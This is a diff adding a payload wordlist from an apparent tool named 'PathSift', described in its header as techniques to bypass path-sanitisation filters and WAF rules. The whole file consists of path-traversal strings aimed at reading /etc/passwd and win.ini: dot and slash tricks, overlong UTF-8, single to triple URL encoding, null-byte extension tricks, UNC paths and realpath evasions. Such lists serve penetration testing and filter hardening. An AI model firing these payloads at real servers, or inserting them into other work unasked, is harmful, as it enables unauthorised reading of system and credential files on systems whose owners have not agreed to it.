@@ -1,0 +1,139 @@
+# PathSift – Filter Bypass Payload Library
+# Techniques to bypass path-sanitization filters and WAF rules.
+
+# ── Double dot expansion ──────────────────────────────────────────────────────
+....//etc/passwd
+....//....//etc/passwd
+....//....//....//etc/passwd
+....//....//....//....//etc/passwd
+..././etc/passwd
+..././..././etc/passwd
+..././..././..././etc/passwd
+....\/etc/passwd
+....\/....\/etc/passwd
+
+# ── Backslash / forward-slash mixing ─────────────────────────────────────────
+..\../etc/passwd
+..\/etc/passwd
+..\/..\/../etc/passwd
+../\etc/passwd
+..\../\../etc/passwd
+../..\etc/passwd
+..\..\/etc/passwd
+
+# ── Unicode / UTF-8 overlong sequences ───────────────────────────────────────
+..%c0%afetc%c0%afpasswd
+..%c1%9cetc%c1%9cpasswd
+..%ef%bc%8fetc%ef%bc%8fpasswd
+%c0%ae%c0%ae/etc/passwd
+%c0%ae%c0%ae/%c0%ae%c0%ae/etc/passwd
+%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%afetc%c0%afpasswd
+..%u2215etc%u2215passwd
+..%u2216etc%u2216passwd
+
+# ── Path normalization bypass ─────────────────────────────────────────────────
+/./etc/passwd
+/etc/./passwd
+/etc/../etc/passwd
+/./etc/./passwd
+/etc/passwd/.
+//etc//passwd
+///etc///passwd
+/etc/passwd%20
+/etc/passwd%09
+
+# ── Extension manipulation ────────────────────────────────────────────────────
+../etc/passwd%00
+../etc/passwd%00.php
+../etc/passwd%00.jpg
+../etc/passwd%00.html
+../etc/passwd%00.txt
+../etc/passwd%00.pdf
+../etc/passwd/.
+../etc/passwd/..
+../etc/passwd%0a
+../etc/passwd%0d
+
+# ── Double extension filter bypass ───────────────────────────────────────────
+../etc/passwd.php
+../etc/passwd.jpg
+../etc/passwd.png
+../etc/passw%64
+../etc/pas%73wd
+
+# ── Slash replacement ─────────────────────────────────────────────────────────
+..%2fetc%2fpasswd
+..%2F..%2fetc%2fpasswd
+..%2F..%2F..%2fetc%2fpasswd
+..%2F..%2F..%2F..%2fetc%2fpasswd
+..%2F..%2F..%2F..%2F..%2fetc%2fpasswd
+
+# ── Double URL encode slash ───────────────────────────────────────────────────
+..%252fetc%252fpasswd
+..%252F..%252fetc%252fpasswd
+..%252F..%252F..%252fetc%252fpasswd
+..%252F..%252F..%252F..%252fetc%252fpasswd
+..%252F..%252F..%252F..%252F..%252fetc%252fpasswd
+
+# ── Triple encode ─────────────────────────────────────────────────────────────
+..%25252fetc%25252fpasswd
+..%25252F..%25252fetc%25252fpasswd
+
+# ── Backslash URL encoded ─────────────────────────────────────────────────────
+..%5cetc%5cpasswd
+..%5C..%5cetc%5cpasswd
+..%5C..%5C..%5cetc%5cpasswd
+..%5c..%5c..%5c..%5cwindows%5cwin.ini
+..%5C..%5Cwindows%5Cwin.ini
+
+# ── Double encoded backslash ──────────────────────────────────────────────────
+..%255cetc%255cpasswd
+..%255C..%255Cwindows%255Cwin.ini
+
+# ── Dot encoding ─────────────────────────────────────────────────────────────
+%2e%2e/etc/passwd
+%2e%2e/%2e%2e/etc/passwd
+%2e%2e%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2fetc%2fpasswd
+%2e%2e%2f%2e%2e%2f%2e%2e%2fetc%2fpasswd
+
+# ── Double encoded dot + slash ────────────────────────────────────────────────
+%252e%252e%252fetc%252fpasswd
+%252e%252e/%252e%252e/etc/passwd
+
+# ── Mixed encoding ────────────────────────────────────────────────────────────
+..%2f..%2fetc/passwd
+..%2f..%2f..%2fetc/passwd
+%2e%2e/etc/passwd
+..%5c../etc/passwd
+..%5C../etc/passwd
+..%2F../etc/passwd
+../..%2Fetc/passwd
+../..%2F..%2Fetc/passwd
+
+# ── UNC paths (Windows network share bypass) ──────────────────────────────────
+\\server\share\etc\passwd
+//server/share/etc/passwd
+\\127.0.0.1\c$\windows\win.ini
+//127.0.0.1/c$/windows/win.ini
+
+# ── Long path components (some WAFs skip long tokens) ─────────────────────────
+//../..///etc/passwd
+.././././././../../etc/passwd
+./././././././../etc/passwd
+
+# ── PHP strip_tags / htmlspecialchars bypass ──────────────────────────────────
+<../>etc/passwd
+<..//>etc/<..//>passwd
+
+# ── Encoded path components with Windows drive letter ────────────────────────
+c%3a\windows\win.ini
+c%3a%5cwindows%5cwin.ini
+C%3a%2fwindows%2fwin.ini
+c%3a%252fwindows%252fwin.ini
+
+# ── Advanced: bypass realpath() with extra components ─────────────────────────
+/etc/./passwd
+/etc//passwd
+/var/../etc/passwd
+/etc/passwd%2F..
